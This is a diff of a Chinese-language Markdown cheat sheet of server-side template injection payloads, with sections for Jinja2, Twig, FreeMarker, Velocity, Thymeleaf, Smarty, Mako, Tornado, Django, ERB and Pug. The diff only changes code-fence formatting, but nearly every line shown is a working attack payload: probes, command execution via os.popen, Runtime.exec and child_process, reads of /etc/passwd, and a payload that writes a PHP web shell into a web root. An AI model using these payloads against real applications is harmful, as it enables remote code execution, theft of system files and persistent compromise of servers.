@@ -12,14 +12,14 @@
 
 ### 读取文件
 
-```
+```text
 {{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}
 {{request.application.__class__.__globals__['__builtins__'].open('/etc/passwd').read()}}
 ```
 
 ### 命令执行
 
-```
+```text
 {{''.__class__.__mro__[2].__subclasses__()[40].__init__.__globals__['os'].popen('id').read()}}
 {{request.__class__.__mro__[2].__subclasses__()|join(',')}}
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
@@ -27,7 +27,7 @@
 
 ### 写文件
 
-```
+```text
 {{''.__class__.__mro__[2].__subclasses__()[40]('/var/www/html/shell.php','w').write('<?php system($_GET["cmd"]);?>')}}
 ```
 
@@ -37,14 +37,14 @@
 
 ### 探测
 
-```
+```text
 {{7*7}}
 {{_self}}
 ```
 
 ### 命令执行
 
-```
+```text
 {{_self.env.display.block_name}}
 {{_self.env.getLoader().getTemplate('test').render()}}
 {{createFunction('system','id')()}}
@@ -56,14 +56,14 @@
 
 ### 探测
 
-```
+```text
 ${7*7}
 ${1+1}
 ```
 
 ### 命令执行
 
-```
+```text
 ${"freemarker.template.utility.Execute"?new()("id")}
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
@@ -71,7 +71,7 @@ ${T(java.lang.Runtime).getRuntime().exec('id')}
 
 ### 读取文件
 
-```
+```text
 ${T(java.lang.Thread).currentThread().contextClassLoader.loadClass("java.io.FileReader").getConstructor(class).newInstance(class.getMethod("getAbsolutePath").invoke(null))}
 ```
 
@@ -81,14 +81,14 @@ ${T(java.lang.Thread).currentThread().contextClassLoader.loadClass("java.io.File
 
 ### 探测
 
-```
+```text
 #set($x='')
 ${7*7}
 ```
 
 ### 命令执行
 
-```
+```text
 #set($rt=$x.class.forName('java.lang.Runtime'))
 $rt.getRuntime().exec('id')
 #set($e=$x.class.forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript'))
@@ -101,14 +101,14 @@ $e.eval('java.lang.Runtime.getRuntime().exec("id")')
 
 ### 探测
 
-```
+```text
 ${7*7}
 *{7*7}
 ```
 
 ### 命令执行
 
-```
+```text
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 ```
 
@@ -118,13 +118,13 @@ ${T(java.lang.Runtime).getRuntime().exec('id')}
 
 ### 探测
 
-```
+```text
 {php}phpinfo(){/php}
 ```
 
 ### 命令执行
 
-```
+```text
 {php}system('id');{/php}
 {Smarty_Internal_Write_File::writeFile($SCRIPT_FILENAME,"<?php system('id');?>",self::clearCompileId())}
 ```
@@ -135,7 +135,7 @@ ${T(java.lang.Runtime).getRuntime().exec('id')}
 
 ### 探测
 
-```
+```text
 ${7*7}
 <%
 print(7*7)
@@ -144,7 +144,7 @@ print(7*7)
 
 ### 命令执行
 
-```
+```text
 ${self.module.compiler.generate_python_code}
 ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').read()}
 ```
@@ -155,14 +155,14 @@ ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').re
 
 ### 探测
 
-```
+```text
 {{7*7}}
 {% import os %}
 ```
 
 ### 命令执行
 
-```
+```text
 {% import os %}
 {{ os.popen('id').read() }}
 ```
@@ -173,7 +173,7 @@ ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').re
 
 ### 探测
 
-```
+```text
 {{7*7}}
 {{request}}
 {{settings.SECRET_KEY}}
@@ -181,7 +181,7 @@ ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').re
 
 ### 命令执行
 
-```
+```text
 {{ request }}
 {{ request.__class__.__mro__[2].__subclasses__() }}
 ```
@@ -192,13 +192,13 @@ ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').re
 
 ### 探测
 
-```
+```text
 <%= 7*7 %>
 ```
 
 ### 命令执行
 
-```
+```text
 <%= system('id') %>
 <%= `id` %>
 <%= File.read('/etc/passwd') %>
@@ -211,14 +211,14 @@ ${self.module.runtime.globals['__builtins__']['__import__']('os').popen('id').re
 
 ### 探测
 
-```
+```text
 = 7*7
 - 7*7
 ```
 
 ### 命令执行
 
-```
+```text
 - var x = process.mainModule.require('child_process').execSync('id')
 = x
 ```
